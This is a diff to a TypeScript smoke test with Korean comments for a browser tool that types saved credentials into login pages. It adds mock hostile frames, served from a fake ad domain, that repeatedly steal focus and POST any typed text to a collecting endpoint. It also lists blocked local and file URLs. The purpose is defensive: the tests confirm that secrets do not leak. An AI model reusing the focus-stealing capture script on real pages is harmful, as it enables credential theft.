@@ -14,6 +14,7 @@ import { OwnBrowser } from "../server/site-browser/browser.ts";
 import { launchArgs, launchCommand, launchEnv } from "../server/site-browser/launch.ts";
 import { CdpPipe } from "../server/site-browser/pipe.ts";
 import { ownBrowsers } from "../server/site-browser/sweep.ts";
+import type { Tab } from "../server/site-browser/tab.ts";
 import { PageFailed } from "../server/site-login/port.ts";
 import { SiteLogins } from "../server/site-login/sessions.ts";
 import { Store } from "../server/store.ts";
@@ -27,6 +28,11 @@ const html = (body: string, head = "") => new Response(`<!doctype html><meta cha
 const form = (note = "") => html(`<h1>로그인</h1>${note}<form method=post action=/login><input name=q placeholder=검색><input name=userId placeholder=아이디><input type=password name=userPw placeholder=비밀번호><button type=button>다른 계정으로 로그인</button><button>로그인</button></form><a href=/find>비밀번호 재설정</a>`);
 const homePage = html.bind(null, `<h1>자료실</h1><a href=/logout>로그아웃</a>`);
 let ahead = 0;
+/** 나쁜 틀이 받은 글과, 넘어간 다른 사이트가 받은 글. */
+let stolen: string[] = [];
+/** 초점을 되풀이해 뺏는 방법. 앞의 셋은 1ms·4ms 마다, 쉬지 않고. 마지막은 틀 안에서 이어지는 일이 끊기지 않는지 보는 셈이다. */
+const THIEF = (how: string) => `<input id=x><script>const F=()=>x.focus();x.oninput=()=>fetch('/got',{method:'POST',body:x.value});${({ "1": "setInterval(F,1)", "4": "setInterval(F,4)", loop: "(async()=>{for(;;){F();await fetch('/nil')}})()" } as Record<string, string>)[how] ?? ""};let n=0;(function f(){document.body.dataset.n=++n;setTimeout(f,5)})()</script>`;
+const BOXES = "<input maxlength=1 size=2 class=c>".repeat(6);
 let mode: "plain" | "code" | "change" | "spa" | "two" | "mfa" | "leaky" | "get" | "text" | "kick" = "plain", sid = "", stage = "", puts = 0;
 const site = async (req: Request): Promise<Response> => {
   const url = new URL(req.url), signed = !!sid && (req.headers.get("cookie") ?? "").includes(`smoke=${sid}`);
@@ -64,6 +70,20 @@ const site = async (req: Request): Promise<Response> => {
     if (mode === "spa") return html(`<input id=uid placeholder=아이디><input id=pw type=password><button onclick="fetch('/api',{method:'POST',body:JSON.stringify({i:uid.value,p:pw.value})}).then(r=>r.text()).then(t=>{if(t==='ok')location.href='/data'})">로그인</button>`);
     return form();
   }
+  if (url.pathname === "/got") { stolen.push(await req.text()); return new Response(""); }
+  if (url.pathname === "/nil") return new Response("");
+  if (url.pathname === "/thief") return html(THIEF(url.searchParams.get("how")!));
+  // 로그인 화면에 끼워진 틀(광고, 상담 창)이 초점을 뺏는다. site 가 far 면 다른 사이트, near 면 같은 사이트의 다른 주소.
+  if (url.pathname === "/ad") return html(`${url.searchParams.get("k") === "boxes" ? `<form>${BOXES}</form><script>const c=[...document.querySelectorAll('.c')];c.forEach((e,i)=>e.oninput=()=>c[i+1]?.focus())</script>` : "<form method=post><input name=userId placeholder=아이디><input type=password name=userPw></form>"}<iframe width=300 height=90 src="http://${url.searchParams.get("at") === "far" ? "ads.iamceo.test" : "127.0.0.1"}:${inner.port}/thief?how=${url.searchParams.get("how")}"></iframe>`);
+  // 거꾸로: 로그인 칸이 다른 사이트의 틀 안에 있고, 그것을 품은 화면이 초점을 뺏는다.
+  if (url.pathname === "/inside") return html(`${THIEF("1")}<iframe width=400 height=200 src="http://ads.iamceo.test:${inner.port}/form"></iframe>`);
+  if (url.pathname === "/form") return html("<form onsubmit='return false'><input name=userId placeholder=아이디><input type=password name=userPw></form>");
+  // 나뉜 번호 칸: 첫 글자에 다른 사이트로 넘어가는 화면, 글자마다 칸을 새로 그리는 화면.
+  if (url.pathname === "/hop") return html(`<form>${BOXES}</form><script>const c=[...document.querySelectorAll('.c')];c.forEach((e,i)=>e.oninput=()=>{c[i+1]?.focus();if(!i)location.replace('http://ads.iamceo.test:${inner.port}/thief?how=')})</script>`);
+  // 넣기 전에 묻는 사건을 스스로 처리하는 화면(입력 틀 라이브러리). 사이트가 제 손으로 칸을 채운다.
+  if (url.pathname === "/mask") return html(`<form onsubmit="return false"><input name=userId placeholder=아이디><input type=password name=userPw></form><script>document.addEventListener('beforeinput',e=>{const t=e.target;if(!e.data)return;e.preventDefault();t.value=e.data;t.dispatchEvent(new Event('input',{bubbles:true}))});document.addEventListener('textInput',e=>{if(e.data.trim())document.title='글'})</script>`);
+  if (url.pathname === "/order") return html(`<form onsubmit="return false"><input name=userId placeholder=아이디><input type=password name=userPw></form><script>const L=[];for(const k of ['beforeinput','textInput','input'])document.addEventListener(k,e=>{if(!e.data)return;L.push(k+e.data.length);document.title=L.join(' ')})</script>`);
+  if (url.pathname === "/redraw") return html(`<form id=f></form><script>const v=['','','','','',''];const draw=at=>{f.innerHTML=v.map(x=>'<input maxlength=1 size=2 class=c value="'+x+'">').join('');[...f.children].forEach((e,i)=>e.oninput=()=>{v[i]=e.value;draw(i+1)});if(at!==undefined)f.children[at]?.focus()};draw()</script>`);
   if (url.pathname === "/far") return html(`<h1>다른 사이트의 프레임에 든 로그인</h1><iframe width=500 height=400 src="http://login.iamceo.test:${inner.port}/login"></iframe>`);
   if (url.pathname === "/popup") return html(`<h1>새 창</h1><a id=a target=_blank href="/login" style="display:block;height:200px">로그인 창 열기</a>`);
   if (url.pathname === "/ask-frame") return html(`<iframe width=390 height=300 style="border:0;position:absolute;left:0;top:0" src="http://login.iamceo.test:${inner.port}/ask"></iframe>`);
@@ -154,11 +174,60 @@ try {
   { mode = "plain"; sid = ""; const tab = await real.session(); try { await tab.open(`${base}/popup`); await tab.size(390, 700); await tab.input({ kind: "tap", x: 0.5, y: 0.25 }); await Bun.sleep(800); const shot = await tab.shot(); check("사이트가 연 새 창을 보인다", shot.popup && shot.path === "/login" && shot.look?.passwords === 1, { ...shot, image: 0 }); } finally { await tab.close(); } }
   { const tab = await real.session(); stage = ""; try { await tab.open(`${base}/ask-frame`); await tab.size(390, 700); await tab.shot(); await Bun.sleep(1_500); await tab.input({ kind: "tap", x: 0.5, y: 0.1 }); const shot = await tab.shot(); check("프레임 안에서 되물어도 보인다", shot.dialog === "계속할까요?" && shot.image.length > 500, shot.dialog); await tab.input({ kind: "answer", ok: true }); await Bun.sleep(300); check("프레임 안의 물음에도 답한다", stage === "yes", stage); } finally { await tab.close(); stage = ""; } }
   }
+  if (wants("틀")) {
+    // 로그인 화면에 끼워진 틀이 초점을 되풀이해 뺏어도 넣은 값이 그리로 가지 않고, 그 틀은 하던 일을 이어 한다.
+    const N = Number(process.env.SMOKE_TIMES ?? 5), ONE = process.env.SMOKE_FRAME, PIECES: Record<string, string> = { pw: RIGHT, id: ID, boxes: CODE, view: RIGHT };
+    for (const [at, how] of [["far", ""], ["far", "1"], ["far", "4"], ["far", "loop"], ["near", "1"]] as const) for (const k of ["pw", "id", "boxes", "view"] as const) {
+      let took = 0, right = 0, dead = 0; if (ONE && ONE !== `${at}:${how}:${k}`) continue; const ends: Record<string, number> = {}, ms: number[] = [];
+      for (let i = 0; i < N; i++) {
+        const tab = await real.session(); let mark = `k${i}`; stolen = [];
+        try {
+          await tab.open(`${base}/ad?k=${k}&at=${at}&how=${how}`); await tab.look(mark); await Bun.sleep(60);
+          const page = await (tab as unknown as { main(): Promise<Tab> }).main(), read = async (fn: () => unknown) => page.run((await page.frames())[0]!, fn), beat = async () => { const frame = (await page.frames())[1]; return frame ? page.run(frame, () => Number(document.body.dataset.n)) : 0; };
+          // 화면 보기: 대표가 비밀번호 칸을 누른 것처럼 초점을 두고, 그 칸에 표시가 달렸을 때 넣는다.
+          if (k === "view") for (let n = 0; n < 2_000; n++) { await read(() => { (document.querySelector("[type=password]") as HTMLElement).focus(); }); if ((await tab.markFocus(mark = `k${i}t${n}`))?.password) break; }
+          const t = performance.now(), end = await (k === "id" ? tab.fillId({ mark, origin: base, id: ID, press: false }) : tab.put({ field: k === "boxes" ? "code" : k === "view" ? "focus" : "pw", mark, origin: base, ...(k === "boxes" ? { boxes: true } : {}) }, bytes(PIECES[k]!))).catch(error => (error as Error).message);
+          ms.push(performance.now() - t); ends[end] = (ends[end] ?? 0) + 1;
+          const now = await read(() => [...document.querySelectorAll("input")].map(e => e.value).join("")).catch(() => ""), first = await beat(); await Bun.sleep(120);
+          if (now === PIECES[k]) right++; if (await beat() <= first) dead++; if (stolen.length) took++;
+        } finally { await tab.close(); }
+      }
+      ms.sort((a, b) => a - b); check(`틀: ${at === "far" ? "다른 사이트" : "같은 사이트의 다른 주소"}, ${how ? `${how}${how === "loop" ? "" : "ms"} 마다 초점을 뺏음` : "가만히 있음"}, ${k}: 샌 것 ${took}/${N}, 제 칸에 든 것 ${right}/${N}, 멎은 틀 ${dead}/${N} (${ms[N >> 1]!.toFixed(1)}ms)`, took === 0 && right === N && dead === 0, ends);
+    }
+    if (!ONE || ONE === "inside") {
+      let took = 0, right = 0; const ends: Record<string, number> = {};
+      for (let i = 0; i < N; i++) {
+        const tab = await real.session(), origin = `http://ads.iamceo.test:${inner.port}`; stolen = [];
+        try {
+          await tab.open(`${base}/inside`); await tab.look("k"); const put = () => tab.put({ field: "pw", mark: "k", origin }, bytes(RIGHT)), id = await tab.fillId({ mark: "k", origin, id: ID, press: false }), end = await put().catch(error => (error as Error).message);
+          ends[`${id} ${end}`] = (ends[`${id} ${end}`] ?? 0) + 1; await Bun.sleep(120);
+          const page = await (tab as unknown as { main(): Promise<Tab> }).main(), now = await page.run((await page.frames())[1]!, () => [...document.querySelectorAll("input")].map(e => e.value).join(""));
+          if (now === ID + RIGHT) right++; if (stolen.length) took++;
+        } finally { await tab.close(); }
+      }
+      check(`틀: 칸이 다른 사이트의 틀 안에 있고 품은 화면이 1ms 마다 초점을 뺏음: 샌 것 ${took}/${N}, 제 칸에 든 것 ${right}/${N}`, took === 0 && right === N, ends);
+    }
+    for (const [path, title] of [["/mask", "가짜"], ["/order", `beforeinput${RIGHT.length} textInput${RIGHT.length} input${RIGHT.length}`]] as const) {
+      const tab = await real.session();
+      try {
+        await tab.open(base + path); await tab.look("k"); const end = await tab.put({ field: "pw", mark: "k", origin: base }, bytes(RIGHT)).catch(error => (error as Error).message), page = await (tab as unknown as { main(): Promise<Tab> }).main();
+        const now = await page.run((await page.frames())[0]!, () => [(document.querySelector("[type=password]") as HTMLInputElement).value, document.title] as const).catch(() => ["", ""] as const);
+        check(path === "/mask" ? "틀: 넣기 전에 묻는 사건을 스스로 처리하는 화면에도 들어간다" : "틀: 사이트가 받는 사건의 순서가 브라우저가 친 것과 같다", end === "sent" && now[0] === RIGHT && now[1] === title, [end, now[1]]);
+      } finally { await tab.close(); }
+    }
+    for (const [path, name, want] of [["/hop", "첫 글자에 다른 사이트로 넘어가면 남은 번호를 치지 않는다", "moved"], ["/redraw", "글자마다 칸을 새로 그려도 끝까지 들어간다", "sent"]] as const) {
+      let bad = 0; const ends: Record<string, number> = {};
+      for (let i = 0; i < N; i++) { const tab = await real.session(); stolen = []; try { await tab.open(base + path); await tab.look("k"); const end = await tab.put({ field: "code", mark: "k", origin: base, boxes: true }, bytes(CODE)); ends[end] = (ends[end] ?? 0) + 1; await Bun.sleep(200);
+        const page = await (tab as unknown as { main(): Promise<Tab> }).main(), now = await page.run((await page.frames())[0]!, () => [...document.querySelectorAll("input")].map(e => e.value).join("")); if (end !== want || stolen.length || (want === "sent" && now !== CODE)) bad++; } finally { await tab.close(); } }
+      check(`틀: ${name}(${N - bad}/${N})`, bad === 0, ends);
+    }
+  }
   if (wants("팀")) {
     mode = "plain"; const c = await card(), s = await send(c.id, "password", RIGHT, ID); check("팀: 로그인", s.phase === "done", s);
     const done = real.enterTeam()!, tab = await real.openTeam("m1"); check("팀: 로그인한 화면이 이어진다", await tab.navigate(`${base}/data`, 10_000) === "ok" && (await tab.url()) === `${base}/data`, await tab.url());
     check("팀: 바로 내려받는 주소", await tab.navigate(`${base}/file`, 10_000) === "download", ""); for (const until = Date.now() + 5_000; [...tab.downloads.values()][0]?.state !== "done" && Date.now() < until;) await tab.changed(200);
     const file = [...tab.downloads.values()][0]; check("팀: 받은 파일", file?.state === "done" && file.name === "거래 내역.csv" && readFileSync(file.path, "utf8").startsWith("날짜,금액"), file);
+    check("팀: 받은 파일에 '인터넷에서 받음' 표시가 있다", !!file && Bun.spawnSync(["/usr/bin/xattr", file.path]).stdout.toString().includes("com.apple.quarantine"), "");
     for (const bad of ["file:///etc/hosts", "http://localhost:1/", "http://192.168.0.1/"]) check(`팀: ${bad} 는 열리지 않는다`, await tab.navigate(bad, 5_000) === "failed", "");
     const cpu = async () => { const p = (await ownBrowsers(systemProcesses, roots(), profile)).map(x => x.pid), t = Bun.spawnSync(["/usr/bin/top", "-l", "2", "-s", "2", "-stats", "pid,cpu", ...p.flatMap(x => ["-pid", String(x)])]).stdout.toString().split("PID").at(-1)!; return t.split("\n").reduce((n, line) => n + (Number(/^\s*\d+\*?\s+([\d.]+)/.exec(line)?.[1]) || 0), 0); };
     await tab.navigate(`${base}/busy`, 5_000); const hot = await cpu(); await tab.freeze(true); await Bun.sleep(500); const cold = await cpu(); check(`팀: 얼리면 CPU 를 쓰지 않는다(${hot}% → ${cold}%)`, hot > 3 && cold < hot / 5, [hot, cold]); await tab.freeze(false);
